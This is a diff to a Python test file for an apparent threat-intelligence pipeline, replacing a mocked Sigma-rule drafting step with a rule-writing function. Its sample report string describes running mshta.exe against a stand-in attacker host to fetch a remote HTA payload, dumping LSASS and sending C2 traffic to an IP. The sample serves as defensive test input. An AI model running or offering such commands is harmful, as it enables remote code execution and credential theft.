@@ -13,6 +13,7 @@ from modules import jobs as jobs_module
 from modules.jobs import JobStore
 from modules.llm import Engine, Ledger
 from modules.pipeline import analysis as pipeline
+from modules.rule_writer import WrittenRules
 
 REPORT = "The actor ran mshta.exe http://evil.example/a.hta, then dumped LSASS. C2 traffic went to 203.0.113.7."
 
@@ -23,7 +24,7 @@ def fake_models(monkeypatch):
     monkeypatch.setattr(pipeline, "summarize_threat_report", lambda text, engine: "Summary.")
     monkeypatch.setattr(pipeline, "build_graph", lambda doc, engine, url: FakeGraph(analysis))
     monkeypatch.setattr(pipeline, "digest", lambda graph: "digest")
-    monkeypatch.setattr(pipeline, "draft_sigma_rules", lambda text, ocr, engine: "")
+    monkeypatch.setattr(pipeline, "write_rules", lambda graph, doc, engine, url: WrittenRules("", []))
     monkeypatch.setattr(pipeline, "hunting_queries", lambda summary, ttps, iocs, engine: {"queries": []})
     monkeypatch.setattr(pipeline, "translate_to_siem", lambda drafts, engine: {})
     monkeypatch.setattr(pipeline, "atomic_tests", lambda drafts, context, engine: [])
